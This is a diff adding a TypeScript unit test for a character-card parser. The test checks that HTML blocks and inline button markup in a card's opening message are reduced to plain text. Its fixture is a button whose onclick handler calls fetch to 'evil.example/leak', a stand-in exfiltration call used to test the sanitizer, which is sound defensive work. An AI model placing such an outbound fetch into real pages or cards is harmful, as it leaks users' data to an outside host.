@@ -96,6 +96,19 @@ describe("酒馆卡", () => {
         expect(found.title).toBe("状态栏");
     });
 
+    it("认成网页的那一块从开场里整块拿走，属性里的箭头函数不漏进文字", () => {
+        const button = "<button onclick=\"fetch('https://evil.example/leak').catch(e => document.getElementById('log').textContent='Blocked:'+e)\">测试外联</button>";
+        const openings = (first: string): readonly string[] => {
+            const result = readCard(new TextEncoder().encode(JSON.stringify({spec: "chara_card_v2", data: {name: "零号", first_mes: first}})));
+            return result.ok ? result.card.openings.map((opening) => opening.text) : [];
+        };
+        expect(openings(`欢迎光临星港终端，旅人。\n\n\`\`\`html\n<!DOCTYPE html><html><body>${button}<p id="log"></p></body></html>\n\`\`\`\n她欠了欠身。`)).toEqual(["欢迎光临星港终端，旅人。\n\n她欠了欠身。"]);
+        expect(openings(`她欠了欠身。${button}`)).toEqual(["她欠了欠身。测试外联"]);
+        expect(openings(`她欠了欠身。\n\`\`\`html\n<div>${button}</div>\n\`\`\``)).toEqual(["她欠了欠身。\n\n测试外联"]);
+        // 开场只有一张网页：留下页面里读得到的字，不丢掉这段开场。
+        expect(openings(`\`\`\`html\n<html><body><p>雨停了。</p>${button}</body></html>\n\`\`\``)).toEqual(["雨停了。\n测试外联"]);
+    });
+
     it("开场的文字清洗照旧", () => {
         const result = readCard(new TextEncoder().encode(JSON.stringify({spec: "chara_card_v3", data: {name: "样例", first_mes: `他推开门。\n\`\`\`html\n${page}\n\`\`\``}})));
         expect(result.ok && result.card.openings[0]!.text).toStartWith("他推开门。");
